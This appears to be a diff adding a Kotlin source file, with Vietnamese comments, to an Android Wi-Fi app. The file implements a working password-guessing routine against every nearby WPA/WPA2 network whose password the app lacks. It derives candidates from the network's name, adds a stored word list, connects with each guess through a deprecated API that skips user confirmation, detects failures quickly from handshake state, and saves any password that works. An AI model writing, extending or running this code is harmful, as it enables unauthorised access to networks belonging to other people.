@@ -1,0 +1,347 @@
+package com.wifimaster.wifi_master
+
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import android.content.IntentFilter
+import android.net.wifi.SupplicantState
+import android.net.wifi.WifiConfiguration
+import android.net.wifi.WifiManager
+import android.os.SystemClock
+import android.util.Log
+import java.text.Normalizer
+import java.util.concurrent.atomic.AtomicBoolean
+
+/**
+ * Dò mật khẩu cho các Wi-Fi WPA/WPA2 đang thấy nhưng chưa có mật khẩu trong app.
+ * Với mỗi mạng, thử: (1) mật khẩu suy ra từ chính tên mạng theo luật, rồi (2) các mật khẩu rời trong sổ.
+ * Dùng API cũ WifiManager.addNetwork (app đặt targetSdk=28) để không phải bấm xác nhận từng mạng.
+ * Một số máy Android 13+ (Samsung, Xiaomi) chặn addNetwork — khi đó trả về UNSUPPORTED.
+ *
+ * Tăng tốc: nghe broadcast báo sai mật khẩu để bỏ cuộc ngay (không chờ hết giờ); thử mạng mạnh trước.
+ */
+object PasswordTester {
+    private const val TAG = "wifiMaster"
+    private const val TIMEOUT_MS = 10_000L
+
+    // Bộ nhớ tăng tốc: một cặp (mạng, mật khẩu) đã thử SAI sẽ bị bỏ qua trong 1 ngày để không
+    // phí thời gian thử lại ở lần quét sau. Chỉ ghi khi lỗi xác thực thật (sai mật khẩu).
+    private const val FAILED_TTL_MS = 24 * 60 * 60 * 1000L
+    // Mật khẩu đúng hoàn tất bắt tay 4 bước trong ~1-2s. Vào bắt tay mà quá mốc này chưa COMPLETED
+    // thì coi là sai → thoát sớm (thay vì chờ hết TIMEOUT_MS) để quét nhanh hơn nhiều.
+    private const val HANDSHAKE_GRACE_MS = 5_000L
+
+    enum class Status { MATCHED, WRONG, UNSUPPORTED, SKIPPED, ERROR }
+
+    // Kết quả thử một mật khẩu. WRONG_CONFIRMED: chắc chắn sai (bắt tay 4 bước thất bại) → cache lại.
+    // WRONG_INCONCLUSIVE: không kết luận được (hết giờ, tín hiệu yếu…) → KHÔNG cache để khỏi bỏ nhầm.
+    private enum class Attempt { MATCHED, WRONG_CONFIRMED, WRONG_INCONCLUSIVE, UNSUPPORTED }
+    private enum class Probe { MATCHED, WRONG, TIMEOUT }
+    data class Result(val ssid: String, val password: String, val status: Status, val message: String? = null)
+
+    @Volatile private var running = false
+    private val cancelled = AtomicBoolean(false)
+    private val dbg = StringBuilder() // nhật ký chẩn đoán, ghi ra file getExternalFilesDir/pt_debug.txt
+
+    fun cancel() { cancelled.set(true) }
+
+    /**
+     * Chạy test trên luồng nền. [onProgress] báo tiến độ, [onDone] gọi đúng một lần với kết quả cuối.
+     */
+    fun run(
+        ctx: Context,
+        onProgress: (done: Int, total: Int, current: String) -> Unit,
+        onDone: (List<Result>) -> Unit,
+    ) = WifiMonitor.io.execute {
+        if (running) { onDone(listOf(Result("", "", Status.ERROR, "busy"))); return@execute }
+        running = true
+        cancelled.set(false)
+        dbg.setLength(0)
+        dbg.appendLine("=== PasswordTester run @${System.currentTimeMillis()} ===")
+        val results = mutableListOf<Result>()
+
+        // Nghe lỗi xác thực để bỏ cuộc ngay khi mật khẩu sai, thay vì chờ hết TIMEOUT.
+        val authError = AtomicBoolean(false)
+        @Suppress("DEPRECATION")
+        val receiver = object : BroadcastReceiver() {
+            override fun onReceive(c: Context?, intent: Intent?) {
+                if (intent?.action == WifiManager.SUPPLICANT_STATE_CHANGED_ACTION &&
+                    intent.getIntExtra(WifiManager.EXTRA_SUPPLICANT_ERROR, -1) == WifiManager.ERROR_AUTHENTICATING
+                ) {
+                    authError.set(true)
+                }
+            }
+        }
+        var registered = false
+        // Mạng chính đang dùng trước khi dò. Máy này không giữ được Wi-Fi chính trong lúc thử
+        // (mỗi lần thử chiếm sóng → rớt mạng), nên sau khi dò xong ta ép nối lại đúng mạng này.
+        var priorNetId = -1
+        try {
+            runCatching {
+                ctx.registerReceiver(receiver, IntentFilter(WifiManager.SUPPLICANT_STATE_CHANGED_ACTION))
+                registered = true
+            }
+
+            val wm = ctx.getSystemService(WifiManager::class.java)
+            val store = WifiStore.get(ctx)
+            @Suppress("DEPRECATION")
+            runCatching { priorNetId = wm.connectionInfo?.networkId ?: -1 }
+            dbg.appendLine("priorNetId=$priorNetId")
+
+            // 1) Các mạng đang thấy. Chỉ giữ mạng WPA/WPA2 (PSK) và ghi lại tín hiệu mạnh nhất mỗi SSID.
+            @Suppress("DEPRECATION")
+            val scan = wm.scanResults
+            if (scan.isEmpty()) { onDone(listOf(Result("", "", Status.ERROR, "no_scan"))); return@execute }
+            val levelBySsid = HashMap<String, Int>()
+            for (r in scan) {
+                val s = WifiMonitor.cleanSsid(r.SSID) ?: continue
+                if ((r.capabilities ?: "").contains("PSK")) {
+                    val lv = r.level
+                    if (lv > (levelBySsid[s] ?: Int.MIN_VALUE)) levelBySsid[s] = lv
+                }
+            }
+
+            // 2) Dò MỌI mạng WPA/WPA2 đang thấy mà app chưa có mật khẩu — kể cả mạng ở nhóm
+            //    "Có thể truy cập" (đã lưu trên máy nhưng app chưa có mật khẩu) VÀ cả mạng đang nối
+            //    (để xác nhận mật khẩu trong sổ và lưu vào Lịch sử). Không lọc theo tín hiệu.
+            //    Sắp mạng mạnh trước để có kết quả sớm.
+            val saved = store.passwordBook().mapTo(HashSet()) { it.first }
+            val prefs = Prefs.of(ctx)
+            val loose = store.passwordList(prefs)
+            // Bộ nhớ mật khẩu-thất-bại: bỏ qua các cặp (mạng, mật khẩu) đã thử sai trong 1 ngày.
+            val failed = loadFailed(prefs)
+            val targets = levelBySsid.keys
+                .filter { it !in saved }
+                .sortedByDescending { levelBySsid[it] ?: Int.MIN_VALUE }
+            // Log chẩn đoán (chỉ tên mạng, không log mật khẩu): vì sao một mạng được/không được dò.
+            dbg.appendLine("psk=${levelBySsid.size} savedPw=${saved.size} current='${WifiMonitor.current}' looseCount=${loose.size} targets=${targets.size}")
+            dbg.appendLine("savedSsids=$saved")
+            for (s in levelBySsid.keys) {
+                dbg.appendLine("net='$s' lvl=${levelBySsid[s]} ${if (s in saved) "skip:hasPassword" else "TEST"}")
+            }
+            Log.i(TAG, "PT targets=${targets.size} current=${WifiMonitor.current}")
+            if (targets.isEmpty()) { onDone(listOf(Result("", "", Status.SKIPPED, "no_candidate"))); return@execute }
+
+            // 3) Thử từng mạng; với mỗi mạng thử lần lượt mật khẩu suy từ tên rồi mật khẩu trong sổ.
+            //    Khớp mạng nào thì lưu mật khẩu mạng đó và chuyển sang mạng tiếp theo.
+            var savedAny = false
+            for ((i, ssid) in targets.withIndex()) {
+                if (cancelled.get()) break
+                onProgress(i, targets.size, ssid)
+                val allPws = LinkedHashSet<String>().apply { addAll(namePasswords(ssid)); addAll(loose) }
+                // Bỏ các mật khẩu đã thử-sai gần đây cho chính mạng này.
+                val pws = allPws.filter { pwKey(ssid, it) !in failed }
+                if (pws.isEmpty()) {
+                    // Mọi mật khẩu đều đã thử-sai trong ngày → bỏ qua, không đụng tới sóng (nhanh).
+                    dbg.appendLine("--- skip '$ssid': ${allPws.size} mật khẩu đã thử-sai gần đây ---")
+                    results += Result(ssid, "", Status.WRONG)
+                    continue
+                }
+                dbg.appendLine("--- try '$ssid' candidates=${pws.size}/${allPws.size} ---")
+                var outcome = Status.WRONG
+                var hitPw = ""
+                var tried = 0
+                for (pw in pws) {
+                    if (cancelled.get()) break
+                    tried++
+                    val a = tryOne(wm, ssid, pw, authError)
+                    if (a == Attempt.MATCHED) { outcome = Status.MATCHED; hitPw = pw; break }
+                    if (a == Attempt.UNSUPPORTED) { outcome = Status.UNSUPPORTED; break }
+                    // Chỉ đánh dấu thất bại khi CHẮC CHẮN sai (bắt tay thất bại), không phải do tín hiệu
+                    // yếu/hết giờ — tránh bỏ nhầm một mật khẩu đúng ở lần quét sau.
+                    if (a == Attempt.WRONG_CONFIRMED) failed[pwKey(ssid, pw)] = System.currentTimeMillis()
+                }
+                dbg.appendLine("=> '$ssid' $outcome after $tried try")
+                results += Result(ssid, hitPw, outcome)
+                if (outcome == Status.MATCHED) {
+                    // Lưu mật khẩu đúng vào sổ để tab Lịch sử cập nhật ngay.
+                    runCatching { store.setPassword(ssid, hitPw) }.onSuccess { savedAny = true }
+                }
+            }
+            onProgress(targets.size, targets.size, "")
+            if (savedAny) WifiStore.notifyChange()
+            runCatching { saveFailed(prefs, failed) } // ghi nhớ các lần sai để lần sau quét nhanh hơn
+            onDone(results)
+        } catch (e: Exception) {
+            Log.e(TAG, "testPasswords: ${e.javaClass.simpleName}", e)
+            onDone(results + Result("", "", Status.ERROR, e.message))
+        } finally {
+            // Khôi phục Wi-Fi chính: ép quay lại ĐÚNG mạng đang dùng trước khi dò, cho nhanh và
+            // không kẹt ở mạng lạ; rồi bật lại mọi mạng để autojoin về sau vẫn bình thường.
+            runCatching {
+                val wm = ctx.getSystemService(WifiManager::class.java)
+                @Suppress("DEPRECATION")
+                wm?.let { m ->
+                    if (priorNetId >= 0) {
+                        m.enableNetwork(priorNetId, true) // true = ưu tiên chọn lại mạng chính
+                        m.reconnect()
+                        // Chờ ngắn tới khi về đúng mạng (tối đa 6s) để người dùng có mạng ngay.
+                        val dl = SystemClock.elapsedRealtime() + 6_000
+                        while (SystemClock.elapsedRealtime() < dl && m.connectionInfo?.networkId != priorNetId) Thread.sleep(300)
+                    }
+                    m.configuredNetworks?.forEach { m.enableNetwork(it.networkId, false) }
+                    m.reconnect()
+                }
+            }
+            if (registered) runCatching { ctx.unregisterReceiver(receiver) }
+            // Ghi nhật ký chẩn đoán ra file để đọc lại sau (sống sót khi adb rớt).
+            runCatching { java.io.File(ctx.getExternalFilesDir(null), "pt_debug.txt").writeText(dbg.toString()) }
+            running = false
+        }
+    }
+
+    /**
+     * Mật khẩu suy ra từ tên Wi-Fi (viết liền, bỏ dấu) theo luật người dùng đặt:
+     *  1) viết thường toàn bộ;
+     *  2) viết hoa chữ cái đầu, còn lại viết thường;
+     *  3) viết hoa chữ cái đầu mỗi từ.
+     *  4) Nếu chưa đủ 8 ký tự thì chèn số đếm 1,2,3… cho đủ 8 (vd: test -> test1234).
+     * Chỉ giữ chuỗi dài 8..63 (ràng buộc mật khẩu WPA). internal để test gọi được.
+     */
+    /** Khoá cache cho cặp (mạng, mật khẩu) — hash ngắn, KHÔNG lưu mật khẩu dạng thô. */
+    private fun pwKey(ssid: String, pw: String): String =
+        java.security.MessageDigest.getInstance("SHA-256").digest("$ssid\u0000$pw".toByteArray())
+            .take(9).joinToString("") { "%02x".format(it) }
+
+    /** Nạp bộ nhớ mật khẩu-thất-bại còn hạn (bỏ các mục đã quá [FAILED_TTL_MS]). */
+    private fun loadFailed(prefs: android.content.SharedPreferences): MutableMap<String, Long> {
+        val raw = prefs.getString("failedPw", null) ?: return HashMap()
+        val now = System.currentTimeMillis()
+        return runCatching {
+            val o = org.json.JSONObject(raw)
+            HashMap<String, Long>().apply {
+                for (k in o.keys()) { val ts = o.optLong(k); if (now - ts in 0 until FAILED_TTL_MS) put(k, ts) }
+            }
+        }.getOrDefault(HashMap())
+    }
+
+    /** Lưu bộ nhớ mật khẩu-thất-bại (giữ tối đa 5000 mục mới nhất cho gọn). */
+    private fun saveFailed(prefs: android.content.SharedPreferences, m: Map<String, Long>) {
+        val trimmed = if (m.size <= 5000) m
+            else m.entries.sortedByDescending { it.value }.take(5000).associate { it.toPair() }
+        val o = org.json.JSONObject()
+        for ((k, v) in trimmed) o.put(k, v)
+        prefs.edit().putString("failedPw", o.toString()).apply()
+    }
+
+    internal fun namePasswords(ssid: String): List<String> {
+        val words = ssid.trim().split(Regex("\\s+"))
+            .map { w -> stripDiacritics(w).filter { it.isLetterOrDigit() } }
+            .filter { it.isNotEmpty() }
+        if (words.isEmpty()) return emptyList()
+        val base = words.joinToString("")
+        val lower = base.lowercase()
+        val capFirst = lower.replaceFirstChar { it.uppercaseChar() }
+        val title = words.joinToString("") { w -> w.lowercase().replaceFirstChar { it.uppercaseChar() } }
+        return listOf(lower, capFirst, title).map { pad8(it) }.filter { it.length in 8..63 }.distinct()
+    }
+
+    /** Chèn số đếm 1,2,3… vào cuối cho đủ 8 ký tự; chuỗi đã đủ dài thì giữ nguyên. */
+    private fun pad8(s: String): String {
+        if (s.length >= 8) return s
+        val sb = StringBuilder(s)
+        var n = 1
+        while (sb.length < 8) { sb.append(n % 10); n++ }
+        return sb.toString()
+    }
+
+    /** Bỏ dấu tiếng Việt (kể cả đ/Đ) để tạo tên "viết liền không dấu". */
+    private fun stripDiacritics(s: String): String =
+        Normalizer.normalize(s, Normalizer.Form.NFD)
+            .replace(Regex("\\p{M}+"), "")
+            .replace('đ', 'd').replace('Đ', 'D')
+
+    /**
+     * Thử một cặp (ssid, password) bằng cách bật đúng cấu hình đó rồi chờ máy nối ĐÚNG mạng ấy.
+     * MATCHED: supplicant hoàn tất và đang ở đúng SSID/netId vừa bật → mật khẩu đúng.
+     * WRONG: lỗi xác thực hoặc hết thời gian chờ mà không vào được đúng mạng → mật khẩu sai
+     *        (máy có thể tự nối lại mạng khác đã lưu; không tính là khớp).
+     * UNSUPPORTED: addNetwork bị từ chối (máy chặn) hoặc Wi-Fi đang tắt → hướng dẫn kết nối thủ công.
+     */
+    @Suppress("DEPRECATION")
+    private fun tryOne(wm: WifiManager, ssid: String, password: String, authError: AtomicBoolean): Attempt {
+        if (!wm.isWifiEnabled) return Attempt.UNSUPPORTED
+        val cfg = WifiConfiguration().apply {
+            SSID = "\"$ssid\""
+            preSharedKey = "\"$password\""
+            allowedKeyManagement.set(WifiConfiguration.KeyMgmt.WPA_PSK)
+            allowedGroupCiphers.set(WifiConfiguration.GroupCipher.CCMP)
+            allowedGroupCiphers.set(WifiConfiguration.GroupCipher.TKIP)
+            allowedPairwiseCiphers.set(WifiConfiguration.PairwiseCipher.CCMP)
+            allowedPairwiseCiphers.set(WifiConfiguration.PairwiseCipher.TKIP)
+            allowedProtocols.set(WifiConfiguration.Protocol.RSN)
+            allowedProtocols.set(WifiConfiguration.Protocol.WPA)
+        }
+        // Dọn cấu hình cũ của chính app cho SSID này để tránh bản trùng / nhầm netId khi xác nhận.
+        runCatching {
+            wm.configuredNetworks?.filter { it.SSID == "\"$ssid\"" }?.forEach { wm.removeNetwork(it.networkId) }
+        }
+        val netId = try {
+            wm.addNetwork(cfg)
+        } catch (e: Exception) {
+            Log.w(TAG, "addNetwork denied: ${e.javaClass.simpleName}")
+            return Attempt.UNSUPPORTED
+        }
+        if (netId < 0) { dbg.appendLine("  '$ssid' pwLen=${password.length} addNetwork=$netId"); return Attempt.UNSUPPORTED }
+
+        val probe = try {
+            wm.disconnect()
+            if (!wm.enableNetwork(netId, true)) { wm.removeNetwork(netId); dbg.appendLine("  '$ssid' enableNetwork=false"); return Attempt.UNSUPPORTED }
+            authError.set(false) // bỏ lỗi cũ trước khi thử mạng này
+            wm.reconnect()
+            awaitConnected(wm, ssid, netId, authError)
+        } catch (e: Exception) {
+            Log.w(TAG, "tryOne: ${e.javaClass.simpleName}")
+            Probe.TIMEOUT
+        }
+        dbg.appendLine("  '$ssid' pwLen=${password.length} netId=$netId probe=$probe authErr=${authError.get()}")
+
+        // Luôn dọn cấu hình tạm, kể cả khi khớp: không để lại side effect.
+        runCatching { wm.removeNetwork(netId) }
+        return when (probe) {
+            Probe.MATCHED -> Attempt.MATCHED
+            Probe.WRONG -> Attempt.WRONG_CONFIRMED
+            Probe.TIMEOUT -> Attempt.WRONG_INCONCLUSIVE
+        }
+    }
+
+    /**
+     * Chờ supplicant hoàn tất ĐÚNG mạng vừa bật — không nhận nhầm khi máy nối lại mạng khác.
+     * Thoát sớm khi bị huỷ hoặc khi có lỗi xác thực (sai mật khẩu).
+     */
+    @Suppress("DEPRECATION")
+    private fun awaitConnected(wm: WifiManager, ssid: String, netId: Int, authError: AtomicBoolean): Probe {
+        val deadline = SystemClock.elapsedRealtime() + TIMEOUT_MS
+        var last = ""
+        var handshakeStart = 0L // thời điểm lần đầu vào giai đoạn bắt tay (0 = chưa vào)
+        while (SystemClock.elapsedRealtime() < deadline) {
+            if (cancelled.get()) { dbg.appendLine("    await '$ssid' cancelled"); return Probe.TIMEOUT }
+            if (authError.get()) { dbg.appendLine("    await '$ssid' authError last=[$last]"); return Probe.WRONG }
+            val info = wm.connectionInfo
+            val st = info?.supplicantState
+            last = "nid=${info?.networkId} ssid='${info?.ssid?.trim('"')}' state=$st"
+            // Chỉ tính khớp khi đang nối ĐÚNG cấu hình vừa bật (netId). Chỉ khi máy giấu
+            // networkId (-1) mới xét tới tên mạng — tránh nhận nhầm cấu hình sẵn có của máy
+            // cho cùng SSID (mạng đã lưu / mạng đang nối).
+            if (info != null && st == SupplicantState.COMPLETED &&
+                (info.networkId == netId || (info.networkId == -1 && info.ssid?.trim('"') == ssid))
+            ) {
+                return Probe.MATCHED
+            }
+            // Đã bắt đầu bắt tay 4 bước? Nếu sau HANDSHAKE_GRACE_MS vẫn chưa COMPLETED → sai mật khẩu.
+            if (st == SupplicantState.ASSOCIATED || st == SupplicantState.FOUR_WAY_HANDSHAKE ||
+                st == SupplicantState.GROUP_HANDSHAKE
+            ) {
+                if (handshakeStart == 0L) handshakeStart = SystemClock.elapsedRealtime()
+            }
+            if (handshakeStart != 0L && SystemClock.elapsedRealtime() - handshakeStart > HANDSHAKE_GRACE_MS) {
+                dbg.appendLine("    await '$ssid' handshake>${HANDSHAKE_GRACE_MS}ms → WRONG last=[$last]")
+                return Probe.WRONG
+            }
+            Thread.sleep(250)
+        }
+        // Hết giờ mà chưa từng vào bắt tay (không với tới AP / tín hiệu yếu) → không kết luận chắc.
+        dbg.appendLine("    await '$ssid' TIMEOUT handshake=${handshakeStart != 0L} want netId=$netId last=[$last]")
+        return Probe.TIMEOUT
+    }
+}
